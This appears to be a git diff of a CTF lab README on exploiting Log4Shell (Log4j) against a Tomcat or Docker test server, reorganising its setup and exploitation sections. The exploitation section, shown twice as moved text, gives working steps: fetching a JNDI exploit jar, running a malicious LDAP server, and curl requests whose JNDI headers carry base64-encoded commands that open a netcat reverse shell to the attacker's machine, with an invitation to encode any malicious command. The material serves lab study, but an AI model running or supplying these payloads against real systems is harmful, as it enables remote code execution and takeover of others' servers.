@@ -1,4 +1,67 @@
-## Configuration
+## Configuration with Vulnerable Tomcat Server
+### Installing Java
+Begin by installing the default Java applications. 
+
+We will need these so that we can implement the vulnerable Log4j version later.
+
+```
+sudo apt update
+sudo apt install default-jdk
+java -version
+```
+This should be an older version, however, it may not matter.
+
+### Installing the Tomcat server
+A user is needed to run the tomcat service. For that, run the following command:
+`sudo useradd -m -U -d /opt/tomcat -s /bin/false tomcat`
+
+Now we can begin installing Tomcat:
+```
+cd /tmp
+wget https://mirror.kiu.ac.ug/apache/tomcat/tomcat-9/v9.0.45/bin/apache-tomcat-9.0.45.tar.gz
+```
+
+Alternatively, you can curl the website:
+```
+curl -O https://mirror.kiu.ac.ug/apache/tomcat/tomcat-9/v9.0.45/bin/apache-tomcat-9.0.45.tar.gz
+```
+
+Extract the download to the `/opt/tomcat/` directory
+```
+sudo mkdir /opt/tomcat
+tar -xf apache-tomcat-9.0.45.tar.gz
+
+## Exploitation
+### Exploitation Steps
+
+On your Kali machine, download the exploit file, unzip it, and run it
+```
+wget https://github.com/black9/Log4shell_JNDIExploit/raw/main/JNDIExploit.v1.2.zip
+unzip JNDIExploit.v1.2.zip
+java -jar JNDIExploit-1.2-SNAPSHOT.jar -i your-private-ip -p 8888
+```
+
+Your Bad LDAP server should now be running on your Kali machine like below
+
+![](https://github.com/richnadeau/Secure-Web-Application-CTF-Nadeau-Notter/blob/main/Screenshots/Log4J/Bad-LDAP.JPG?raw=true)
+
+You can now trigger the exploit by running this following command on Kali (the -H command puts in a custom header of your choosing):
+
+`curl target-ip-address:8080 -H 'X-Api-Version: ${jndi:ldap://attacker-ip:1389/Basic/Command/Base64/bWtub2QgL3RtcC9iYWNrcGlwZSBw}'`
+
+`curl target-ip-address:8080 -H 'X-Api-Version: ${jndi:ldap://attacker-ip:1389/Basic/Command/Base64/L2Jpbi9zaCAwPC90bXAvYmFja3BpcGUgfCBuYyAxOTIuMTY4LjEuMTAxIDQ0NDQgMT4vdG1wL2JhY2twaXBl}'`
+
+You can put in any command you want after the "Base64" part of the URL. You just need to make sure it is encoded in Base64. Below is a good source for encoding malicious commands that you want to run on the target box.
+
+https://www.base64encode.org/
+
+**NOTE:** In the example shown above, I curled both `mknod /tmp/backpipe p` and `/bin/sh 0</tmp/backpipe | nc 192.168.1.101 4444 1>/tmp/backpipe` encoded in base64 to the target box (192.168.1.100) so that it would open a reverse shell on my Kali box (192.168.1.101). I opened up a listener on my Kali machine using `nc -nlvp 4444` before running the exploit so that I would connect to the target machine using netcat. There are many different ways you can gain access to the box as you can send any remote commands over to the target box that you want as long as they are encoded via Base64, this is just the way we did it!
+
+Below is a screenshot of a successful exploitation of Log4J.
+
+![](https://github.com/richnadeau/Secure-Web-Application-CTF-Nadeau-Notter/blob/main/Screenshots/Log4J/Working-Exploit.JPG?raw=true)
+
+## Configuration with Example Vulnerable Webserver
 ### Install Docker
 ```
 sudo apt install docker
@@ -37,37 +100,10 @@ Build the docker file so that your target server can be vulnerable to Log4J:
 docker build . -t vulnerable-app
 docker run -p 8080:8080 --name vulnerable-app --rm vulnerable-app
 ```
-## Exploitation
-### Exploitation Steps
-
-On your Kali machine, download the exploit file, unzip it, and run it
-```
-wget https://github.com/black9/Log4shell_JNDIExploit/raw/main/JNDIExploit.v1.2.zip
-unzip JNDIExploit.v1.2.zip
-java -jar JNDIExploit-1.2-SNAPSHOT.jar -i your-private-ip -p 8888
-```
-
-Your Bad LDAP server should now be running on your Kali machine like below
-
-![](https://github.com/richnadeau/Secure-Web-Application-CTF-Nadeau-Notter/blob/main/Screenshots/Log4J/Bad-LDAP.JPG?raw=true)
-
-You can now trigger the exploit by running this following command on Kali (the -H command puts in a custom header of your choosing):
-
-`curl target-ip-address:8080 -H 'X-Api-Version: ${jndi:ldap://attacker-ip:1389/Basic/Command/Base64/bWtub2QgL3RtcC9iYWNrcGlwZSBw}'`
-
-`curl target-ip-address:8080 -H 'X-Api-Version: ${jndi:ldap://attacker-ip:1389/Basic/Command/Base64/L2Jpbi9zaCAwPC90bXAvYmFja3BpcGUgfCBuYyAxOTIuMTY4LjEuMTAxIDQ0NDQgMT4vdG1wL2JhY2twaXBl}'`
-
-You can put in any command you want after the "Base64" part of the URL. You just need to make sure it is encoded in Base64. Below is a good source for encoding malicious commands that you want to run on the target box.
-
-https://www.base64encode.org/
-
-**NOTE:** In the example shown above, I curled both `mknod /tmp/backpipe p` and `/bin/sh 0</tmp/backpipe | nc 192.168.1.101 4444 1>/tmp/backpipe` encoded in base64 to the target box (192.168.1.100) so that it would open a reverse shell on my Kali box (192.168.1.101). I opened up a listener on my Kali machine using `nc -nlvp 4444` before running the exploit so that I would connect to the target machine using netcat. There are many different ways you can gain access to the box as you can send any remote commands over to the target box that you want as long as they are encoded via Base64, this is just the way we did it!
-
-Below is a screenshot of a successful exploitation of Log4J.
-
-![](https://github.com/richnadeau/Secure-Web-Application-CTF-Nadeau-Notter/blob/main/Screenshots/Log4J/Working-Exploit.JPG?raw=true)
 
 ## Worked Cited
 https://github.com/christophetd/log4shell-vulnerable-app
 
 https://shadowslayerqwerty.medium.com/creating-a-netcat-reverse-shell-without-e-89b45134de99 (Reverse Shell working with NC being weird)
+
+https://www.makeuseof.com/a-step-by-step-guide-to-installing-apache-tomcat-linux/ 
